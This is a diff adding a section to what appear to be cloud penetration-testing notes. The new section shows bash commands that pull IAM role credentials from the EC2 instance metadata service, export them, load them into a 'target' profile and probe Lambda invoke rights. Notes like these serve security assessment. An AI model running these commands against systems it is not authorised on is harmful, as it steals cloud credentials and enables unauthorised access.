@@ -15,6 +15,20 @@ Check if origin access control is enforced, and block public access = on.
 
 #### Enumerating compromised profiles - run get-caller-identity first! 
 
+A deployment might cache their creds like thus: 
+
+```bash
+TOKEN=$(curl -s -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600")
+curl -s -H "X-aws-ec2-metadata-token: $TOKEN" http://169.254.169.254/latest/meta-data/iam/security-credentials/ec2-param-role
+CREDS=$(curl -s -H "X-aws-ec2-metadata-token: $TOKEN" http://169.254.169.254/latest/meta-data/iam/security-credentials/ec2-param-role)
+export AWS_ACCESS_KEY_ID=$(echo "$CREDS" | jq -r .AccessKeyId)
+export AWS_SECRET_ACCESS_KEY=$(echo "$CREDS" | jq -r .SecretAccessKey)
+export AWS_SESSION_TOKEN=$(echo "$CREDS" | jq -r .Token)
+```
+
+Then run `aws configure --profile target` to key in the access key, secret key, and token. 
+
+
 Check if target profile can run lambda functions: <br/> 
 `aws --profile target lambda invoke --function-name arn:aws:lambda:us-east-1:123456789012:function:nonexistent-function outfile` 
 
